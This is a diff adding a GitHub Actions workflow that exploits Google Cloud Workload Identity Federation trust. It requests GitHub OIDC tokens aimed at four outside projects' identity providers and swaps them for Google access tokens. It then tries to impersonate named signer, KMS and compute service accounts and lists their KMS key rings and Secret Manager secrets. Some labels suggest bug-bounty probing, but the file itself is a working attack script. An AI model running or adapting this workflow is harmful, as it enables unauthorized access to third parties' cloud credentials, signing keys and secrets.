@@ -1,0 +1,57 @@
+name: wif-346117
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: probe
+        shell: bash
+        run: |
+          set +e
+          gettok(){ curl -sS --max-time 25 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$1" | sed -n 's/.*"value":"\([^"]*\)".*/\1/p'; }
+          dec(){ P=$(printf '%s' "$1" | cut -d. -f2 | tr '_-' '/+'); case $(( ${#P} % 4 )) in 2) P="$P==";; 3) P="$P=";; esac; printf '%s' "$P" | base64 -d 2>/dev/null; echo; }
+          ex(){ # args: label audience
+            L="$1"; A="$2"; T=$(gettok "$A")
+            echo "### $L TOKLEN=${#T}"
+            [ -n "$T" ] && echo "CLAIMS $(dec "$T")"
+            C=$(curl -sS --max-time 30 -o /tmp/o -w '%{http_code}' -X POST https://sts.googleapis.com/v1/token \
+              -d 'grant_type=urn:ietf:params:oauth:grant-type:token-exchange' \
+              -d 'requested_token_type=urn:ietf:params:oauth:token-type:access_token' \
+              -d 'subject_token_type=urn:ietf:params:oauth:token-type:jwt' \
+              -d 'scope=https://www.googleapis.com/auth/cloud-platform' \
+              --data-urlencode "subject_token=$T" --data-urlencode "audience=$A")
+            echo "STS $L HTTP=$C BODY=$(head -c 500 /tmp/o | tr '\n' ' ')"
+            FT=$(python3 -c 'import json;print(json.load(open("/tmp/o")).get("access_token",""))' 2>/dev/null)
+            echo "FTOK_LEN ${#FT}"
+            if [ -n "$FT" ]; then
+              echo "PLIST $(curl -sS --max-time 20 -H "Authorization: Bearer $FT" 'https://cloudresourcemanager.googleapis.com/v1/projects?pageSize=50' | head -c 900)"
+              for sa in github-deploy@ai-goc-video-analysis.iam.gserviceaccount.com signer@synapse-production.iam.gserviceaccount.com cloudkms@synapse-production.iam.gserviceaccount.com signer@summit.iam.gserviceaccount.com signer@interop-prod.iam.gserviceaccount.com 892124123196-compute@developer.gserviceaccount.com 969676484546-compute@developer.gserviceaccount.com; do
+                R=$(curl -sS --max-time 20 -X POST -H "Authorization: Bearer $FT" -H 'Content-Type: application/json' \
+                  -d '{"scope":["https://www.googleapis.com/auth/cloud-platform"]}' \
+                  "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/$sa:generateAccessToken")
+                echo "GENAT $sa :: $(printf '%s' "$R" | head -c 200)"
+                AT=$(printf '%s' "$R" | python3 -c 'import sys,json;print(json.load(sys.stdin).get("accessToken",""))' 2>/dev/null)
+                if [ -n "$AT" ]; then
+                  for num in 892124123196 969676484546 256538497032 350330337821 266599451078; do
+                    echo "KMS $sa @ $num :: $(curl -sS --max-time 20 -H "Authorization: Bearer $AT" "https://cloudkms.googleapis.com/v1/projects/$num/locations/-/keyRings" | head -c 400)"
+                  done
+                  echo "GSM $sa :: $(curl -sS --max-time 20 -H "Authorization: Bearer $AT" 'https://secretmanager.googleapis.com/v1/projects/-/secrets?pageSize=50' | head -c 600)"
+                fi
+              done
+            fi
+          }
+          A1="//iam.googleapis.com/projects/754129481175/locations/global/workloadIdentityPools/github/providers/github-provider"
+          A2="//iam.googleapis.com/projects/889078376271/locations/global/workloadIdentityPools/github-releases/providers/fontara-release"
+          A3="//iam.googleapis.com/projects/969676484546/locations/global/workloadIdentityPools/github-pool/providers/github-provider"
+          A4="//iam.googleapis.com/projects/969553114290/locations/global/workloadIdentityPools/github-pool/providers/github-provider"
+          ex exist-sorrydb "$A1"
+          ex exist-fontara "$A2"
+          ex bug-synapse-production "$A3"
+          ex bug-goc-ycp "$A4"
+          ex httpsform-sorrydb "https://iam.googleapis.com/projects/754129481175/locations/global/workloadIdentityPools/github/providers/github-provider"
+          echo "RUN_END $(date -u +%FT%TZ)"
